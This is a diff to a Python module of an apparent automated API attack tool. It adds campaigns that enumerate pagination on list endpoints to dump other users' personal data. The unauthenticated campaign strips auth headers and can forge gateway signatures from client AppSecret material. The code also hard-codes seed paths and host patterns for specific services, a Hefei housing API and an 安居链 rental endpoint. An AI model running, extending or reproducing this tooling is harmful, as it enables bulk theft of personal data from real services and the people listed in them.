@@ -4,6 +4,8 @@
 Families (not app-specific):
   phone_enum, wallet_by_userid, order_lookup, partner_tenant_read,
   zero_auth_write, store_file_export, oauth_cc_zero_auth,
+  authz_list_overread (authenticated collection / pagination mass PII),
+  unauth_list_read (no user login + client AppSecret/sign + pagelist PII),
   plus plane_seed from api_plane_index.
 """
 from __future__ import annotations
@@ -75,6 +77,29 @@ OAUTH_CC_LEAK_PATH_RE = re.compile(
     r'cinema/mobile/info$|cinema/mobile/info\b|getCinemaRetail|retailStoreInfo|'
     r'goodsSalesGroup|getSalesGroupList|salesDetail|StoreCardSales|'
     r'hdfiles|businessLicen|营业执照|license)',
+    re.I,
+)
+# Authenticated list collection overread (e.g. 安居链 rentUser/list)
+LIST_OVERREAD_PATH_RE = re.compile(
+    r'(rentUser|rent.?user|/lease-api/|'
+    r'(?:user|customer|tenant|renter|member|lessee)s?(?:List|/list\b)|'
+    r'pageList|pageQuery|queryPage|/m/.+/list|'
+    r'getUserList|getCustomerList|getTenantList|queryUserPage|user/page)',
+    re.I,
+)
+LIST_OVERREAD_NOISE_RE = re.compile(
+    r'(banner|getConf|getModel|world_city|dict(?:ionary)?|/config\b|/menu\b|'
+    r'region|province|cityFloor|priceList$|modelList|getNearest)',
+    re.I,
+)
+PAGE_FIELD_RE = re.compile(
+    r'^(pageNum|page_num|pageNo|page_no|pageIndex|page_index|page|current|currentPage)$',
+    re.I,
+)
+# Unauthenticated business list dump (合肥住房 getpagelist class)
+UNAUTH_LIST_PATH_RE = re.compile(
+    r'(getpagelist|getPageList|pageList|availability/.+list|entruesell|'
+    r'entrue.?sell|house/.+list|clf_appchart|/wechatapiclf/)',
     re.I,
 )
 NOISE_PATH_RE = re.compile(
@@ -150,6 +175,14 @@ COVERAGE_FAMILY_SPECS: Dict[str, Dict[str, Any]] = {
     'oauth_cc_zero_auth': {
         'campaigns': {'oauth_cc_probe'},
         'path_re': OAUTH_CC_LEAK_PATH_RE,
+    },
+    'authz_list_overread': {
+        'campaigns': {'authz_list_overread'},
+        'path_re': LIST_OVERREAD_PATH_RE,
+    },
+    'unauth_list_read': {
+        'campaigns': {'unauth_list_read'},
+        'path_re': UNAUTH_LIST_PATH_RE,
     },
 }
 
@@ -434,7 +467,7 @@ def _mk_target(
         'allow_weak_m0': allow_weak_m0,
         'content_oracle': campaign in {
             'phone_enum', 'partner_tenant_read', 'store_file_export', 'order_lookup',
-            'oauth_cc_probe',
+            'oauth_cc_probe', 'authz_list_overread', 'unauth_list_read',
         },
     }
     if extra:
@@ -800,6 +833,329 @@ def select_order_lookup_targets(
     return out
 
 
+def _synth_list_page_item(
+    template: Dict[str, Any],
+    *,
+    path: str,
+    method: str,
+    page_field: str,
+    page_value: str,
+    page_size: int = 20,
+) -> Dict[str, Any]:
+    """Build a list/pagination request while keeping session headers from HAR."""
+    req = copy.deepcopy(template.get('request') or {})
+    url = req.get('url') or ''
+    parsed = urlparse(url)
+    scheme = parsed.scheme or 'https'
+    host = parsed.netloc
+    method_u = (method or req.get('method') or 'GET').upper()
+    headers = dict(req.get('headers') or {})
+    size_field = 'pageSize'
+    # Prefer size field already present on template
+    for bag in (req.get('query') or {}, req.get('body_form') or {}, req.get('body_json') or {}):
+        if not isinstance(bag, dict):
+            continue
+        for k in bag.keys():
+            if re.search(r'^(pageSize|page_size|size|limit|pageSize)$', str(k), re.I):
+                size_field = str(k)
+                break
+    page_coerced: Any = int(page_value) if str(page_value).isdigit() else page_value
+    size_coerced: Any = int(page_size)
+    if method_u == 'GET':
+        query = {page_field: str(page_coerced), size_field: str(size_coerced)}
+        body_form: Dict[str, Any] = {}
+        body_json = None
+    else:
+        query = {}
+        body_json = {page_field: page_coerced, size_field: size_coerced}
+        body_form = {}
+        if not any(k.lower() == 'content-type' for k in headers):
+            headers['Content-Type'] = 'application/json;charset=UTF-8'
+    req.update({
+        'url': f'{scheme}://{host}{path}',
+        'path': path,
+        'method': method_u,
+        'query': query,
+        'body_form': body_form,
+        'body_json': body_json,
+        'headers': headers,
+    })
+    return {
+        'har_index': 0,
+        'request': req,
+        'response_status': 200,
+        'response_body': None,
+        'synthetic': True,
+    }
+
+
+def select_authz_list_overread_targets(
+    paths: List[Tuple[str, Optional[Dict[str, Any]], str]],
+    multiset: Dict[str, List[str]],
+    host_templates: Dict[str, Dict[str, Any]],
+    *,
+    max_targets: int = 8,
+) -> List[Dict[str, Any]]:
+    """Target authenticated list APIs and mutate pageNum to detect collection overread.
+
+    PoC pattern (安居链 rentUser/list): keep user token, call list with pagination;
+    foreign plaintext PII + large total / page shift ⇒ LikelyCRBD-DataLeak.
+    """
+    out: List[Dict[str, Any]] = []
+    ordered = sorted(
+        paths,
+        key=lambda t: (
+            0 if re.search(r'rentUser|lease-api|customerList|userList|tenant', t[0] or '', re.I) else 1,
+            0 if t[1] is not None else 1,
+            0 if LIST_OVERREAD_PATH_RE.search(t[0] or '') else 2,
+            t[0] or '',
+        ),
+    )
+    for path, item, _src in ordered:
+        if not LIST_OVERREAD_PATH_RE.search(path):
+            continue
+        if LIST_OVERREAD_NOISE_RE.search(path):
+            continue
+        field = 'pageNum'
+        primary = '1'
+        donor = '2'
+        method = 'GET'
+        page_size = 20
+        if item:
+            req = item.get('request') or {}
+            method = (req.get('method') or 'GET').upper()
+            f2, p2 = _pick_field(req, PAGE_FIELD_RE)
+            if f2:
+                field = f2
+                primary = str(p2 or '1')
+            # Keep original pageSize when present
+            for bag in (req.get('query') or {}, req.get('body_form') or {}, req.get('body_json') or {}):
+                if not isinstance(bag, dict):
+                    continue
+                for k, v in bag.items():
+                    if re.search(r'^(pageSize|page_size|size|limit)$', str(k), re.I):
+                        try:
+                            page_size = max(1, int(v if not isinstance(v, list) else v[0]))
+                        except (TypeError, ValueError):
+                            page_size = 20
+                        break
+            # Ensure page field exists on the request for mutation
+            if method == 'GET':
+                q = dict(req.get('query') or {})
+                if field not in q:
+                    q[field] = primary
+                if not any(re.search(r'pageSize|page_size|size|limit', str(k), re.I) for k in q):
+                    q['pageSize'] = str(page_size)
+                req = dict(req)
+                req['query'] = q
+                item = dict(item)
+                item['request'] = req
+            else:
+                body = req.get('body_json')
+                if not isinstance(body, dict):
+                    body = dict(req.get('body_form') or {})
+                body = dict(body)
+                if field not in body:
+                    body[field] = int(primary) if str(primary).isdigit() else primary
+                if not any(re.search(r'pageSize|page_size|size|limit', str(k), re.I) for k in body):
+                    body['pageSize'] = page_size
+                req = dict(req)
+                req['body_json'] = body
+                item = dict(item)
+                item['request'] = req
+        else:
+            if not host_templates:
+                continue
+            tmpl = _pick_host_template(host_templates, path=path)
+            if not tmpl:
+                continue
+            item = _synth_list_page_item(
+                tmpl, path=path, method='GET', page_field=field,
+                page_value=primary, page_size=page_size,
+            )
+            method = 'GET'
+        # Donor = next page (pagination enum). If primary already high, try +1.
+        if str(primary).isdigit():
+            donor = str(int(primary) + 1)
+        else:
+            donor = '2'
+        if donor == str(primary):
+            donor = '2' if str(primary) != '2' else '3'
+        score = 22.0
+        if re.search(r'rentUser|lease-api|customerList|userList', path, re.I):
+            score = 26.0
+        out.append(_mk_target(
+            campaign='authz_list_overread',
+            path=path,
+            field=field,
+            primary=str(primary),
+            donor=str(donor),
+            donor_class='synthetic',
+            item=item,
+            method=method,
+            score=score,
+            allow_weak_m0=False,  # must keep login token (authz gap, not zero-auth)
+            extra={
+                'content_oracle': True,
+                'require_response_delta': False,
+                'list_page_size': page_size,
+                'note': 'authz_list_overread_page_enum',
+            },
+        ))
+        if len(out) >= max_targets:
+            break
+    return out
+
+
+def select_unauth_list_read_targets(
+    paths: List[Tuple[str, Optional[Dict[str, Any]], str]],
+    multiset: Dict[str, List[str]],
+    host_templates: Dict[str, Dict[str, Any]],
+    *,
+    max_targets: int = 8,
+    client_sign_material: Optional[Dict[str, Any]] = None,
+) -> List[Dict[str, Any]]:
+    """No-user-login list dump (合肥住房 class): strip Authorization, page enum, PII oracle.
+
+    When client AppId/AppSecret material is present, execute path will forge gateway
+    sign headers. Targeting still works without material (pure unauth strip).
+    """
+    out: List[Dict[str, Any]] = []
+    ordered = sorted(
+        paths,
+        key=lambda t: (
+            0 if re.search(r'getpagelist|availability|entruesell|clf_appchart', t[0] or '', re.I) else 1,
+            0 if t[1] is not None else 1,
+            0 if UNAUTH_LIST_PATH_RE.search(t[0] or '') else 2,
+            t[0] or '',
+        ),
+    )
+    # Always seed canonical hefei-like paths when material exists / host available
+    seeded_paths = list(ordered)
+    known = {
+        '/clf_appchart_api/house/availability/getpagelist',
+        '/clf_appchart_api/entrueselllog/getpagelist',
+    }
+    have = {(p or '').lower() for p, _i, _s in ordered}
+    for kp in known:
+        if kp.lower() not in have and (client_sign_material or host_templates):
+            seeded_paths.insert(0, (kp, None, 'seed'))
+
+    for path, item, _src in seeded_paths:
+        if not UNAUTH_LIST_PATH_RE.search(path) and path not in known:
+            continue
+        if LIST_OVERREAD_NOISE_RE.search(path):
+            continue
+        field = 'page'
+        primary = '1'
+        donor = '2'
+        method = 'POST'
+        page_size = 20
+        size_field = 'limit'
+        if item:
+            req = item.get('request') or {}
+            method = (req.get('method') or 'POST').upper()
+            f2, p2 = _pick_field(req, PAGE_FIELD_RE)
+            if f2:
+                field, primary = f2, str(p2 or '1')
+            for bag in (req.get('query') or {}, req.get('body_form') or {}, req.get('body_json') or {}):
+                if not isinstance(bag, dict):
+                    continue
+                for k, v in bag.items():
+                    if re.search(r'^(pageSize|page_size|size|limit)$', str(k), re.I):
+                        size_field = str(k)
+                        try:
+                            page_size = max(1, int(v if not isinstance(v, list) else v[0]))
+                        except (TypeError, ValueError):
+                            page_size = 20
+            # Ensure page/limit on body for POST
+            if method in {'POST', 'PUT', 'PATCH'}:
+                body = req.get('body_json')
+                if not isinstance(body, dict):
+                    body = dict(req.get('body_form') or {})
+                body = dict(body)
+                body.setdefault(field, int(primary) if str(primary).isdigit() else primary)
+                body.setdefault(size_field, page_size)
+                req = dict(req)
+                req['body_json'] = body
+                req['method'] = method
+                item = dict(item)
+                item['request'] = req
+            else:
+                q = dict(req.get('query') or {})
+                q.setdefault(field, primary)
+                q.setdefault(size_field, str(page_size))
+                req = dict(req)
+                req['query'] = q
+                item = dict(item)
+                item['request'] = req
+        else:
+            if not host_templates:
+                continue
+            tmpl = _pick_host_template(host_templates, path=path)
+            if not tmpl:
+                continue
+            # Prefer hefei host if present
+            for h, it in host_templates.items():
+                if re.search(r'hfzfzlw|wechatapiclf', h, re.I):
+                    tmpl = it
+                    break
+            item = _synth_list_page_item(
+                tmpl, path=path, method='POST', page_field=field,
+                page_value=primary, page_size=page_size,
+            )
+            # Force JSON body page/limit (合肥 style)
+            req = dict(item.get('request') or {})
+            req['method'] = 'POST'
+            req['query'] = {}
+            req['body_json'] = {
+                field: int(primary) if str(primary).isdigit() else primary,
+                'limit': page_size,
+            }
+            req['body_form'] = {}
+            headers = dict(req.get('headers') or {})
+            headers['Content-Type'] = 'application/json;charset=UTF-8'
+            # Ensure no user auth on synthetic unauth target
+            for k in list(headers):
+                if k.lower() in {'authorization', 'cookie', 'token'}:
+                    headers.pop(k, None)
+            req['headers'] = headers
+            item['request'] = req
+            method = 'POST'
+        if str(primary).isdigit():
+            donor = str(int(primary) + 1)
+        else:
+            donor = '2'
+        score = 24.0
+        if re.search(r'getpagelist|availability|entruesell', path, re.I):
+            score = 28.0
+        if client_sign_material and client_sign_material.get('ok'):
+            score += 2.0
+        out.append(_mk_target(
+            campaign='unauth_list_read',
+            path=path,
+            field=field,
+            primary=str(primary),
+            donor=str(donor),
+            donor_class='synthetic',
+            item=item,
+            method=method,
+            score=score,
+            allow_weak_m0=True,
+            extra={
+                'content_oracle': True,
+                'require_response_delta': False,
+                'strip_auth': True,
+                'zero_auth': True,
+                'attach_client_sign': bool(client_sign_material and client_sign_material.get('ok')),
+                'note': 'unauth_list_read_page_enum',
+            },
+        ))
+        if len(out) >= max_targets:
+            break
+    return out
+
+
 def select_partner_tenant_targets(
     paths: List[Tuple[str, Optional[Dict[str, Any]], str]],
     multiset: Dict[str, List[str]],
@@ -1072,6 +1428,7 @@ def select_plane_seed_targets(
             WALLET_PATH_RE.search(path) or PARTNER_PATH_RE.search(path)
             or ZERO_AUTH_WRITE_PATH_RE.search(path) or PHONE_PATH_RE.search(path)
             or ORDER_PATH_RE.search(path) or STORE_EXPORT_PATH_RE.search(path)
+            or LIST_OVERREAD_PATH_RE.search(path)
             or plane_id in {
                 'account_state_wallet', 'user_profile_personal_info', 'realname_verification',
             }
@@ -1081,7 +1438,12 @@ def select_plane_seed_targets(
         method = str(ent.get('method') or 'GET').upper()
         if method == 'UNKNOWN':
             method = 'GET'
-        if plane_id == 'account_state_wallet' or WALLET_PATH_RE.search(path):
+        if LIST_OVERREAD_PATH_RE.search(path) and not LIST_OVERREAD_NOISE_RE.search(path):
+            field = 'pageNum'
+            primary = '1'
+            campaign = 'authz_list_overread'
+            score = 16.0
+        elif plane_id == 'account_state_wallet' or WALLET_PATH_RE.search(path):
             field = 'userid'
             primary = (multiset.get('userid') or multiset.get('userId') or ['10001'])[0]
             campaign = 'wallet_by_userid'
@@ -1120,15 +1482,22 @@ def select_plane_seed_targets(
         tmpl = _pick_host_template(host_templates, path=path)
         if not tmpl:
             continue
-        item = _synth_item_from_template(
-            tmpl, path=path, method=method, field=field, value=str(primary),
-        )
-        item['synthetic'] = True
-        donors = (
-            synthetic_phone_donors(primary)
-            if campaign == 'phone_enum'
-            else ssp._synthetic_object_donors(str(primary))
-        )
+        if campaign == 'authz_list_overread':
+            item = _synth_list_page_item(
+                tmpl, path=path, method=method, page_field=field,
+                page_value=str(primary), page_size=20,
+            )
+            donors = ['2']
+        else:
+            item = _synth_item_from_template(
+                tmpl, path=path, method=method, field=field, value=str(primary),
+            )
+            item['synthetic'] = True
+            donors = (
+                synthetic_phone_donors(primary)
+                if campaign == 'phone_enum'
+                else ssp._synthetic_object_donors(str(primary))
+            )
         if not donors:
             continue
         extra: Dict[str, Any] = {'plane_id': plane_id, 'plane_seeded': True}
@@ -1137,6 +1506,12 @@ def select_plane_seed_targets(
                 'strip_auth': True,
                 'zero_auth': True,
                 'session_override_donor': {'token': ''},
+            })
+        if campaign == 'authz_list_overread':
+            extra.update({
+                'content_oracle': True,
+                'require_response_delta': False,
+                'note': 'authz_list_overread_page_enum',
             })
         out.append(_mk_target(
             campaign=campaign,
@@ -1149,7 +1524,7 @@ def select_plane_seed_targets(
             method=method,
             score=score,
             is_write=(campaign == 'zero_auth_write'),
-            allow_weak_m0=True,
+            allow_weak_m0=(campaign != 'authz_list_overread'),
             extra=extra,
         ))
         if len(out) >= max_targets:
@@ -1165,6 +1540,7 @@ def select_generic_coverage_campaigns(
     multiset: Dict[str, List[str]],
     max_targets: int = 20,
     oauth_material: Optional[Dict[str, Any]] = None,
+    client_sign_material: Optional[Dict[str, Any]] = None,
 ) -> List[Dict[str, Any]]:
     plane = _load_plane_doc(pack)
     host_templates = _har_host_templates(har_path)
@@ -1181,6 +1557,11 @@ def select_generic_coverage_campaigns(
             ),
         )
     buckets.extend([
+        select_unauth_list_read_targets(
+            paths, multiset, host_templates, max_targets=8,
+            client_sign_material=client_sign_material,
+        ),
+        select_authz_list_overread_targets(paths, multiset, host_templates, max_targets=8),
         select_partner_tenant_targets(paths, multiset, host_templates, max_targets=8),
         select_wallet_by_userid_targets(paths, multiset, host_templates, max_targets=4),
         select_order_lookup_targets(paths, multiset, host_templates, max_targets=4),
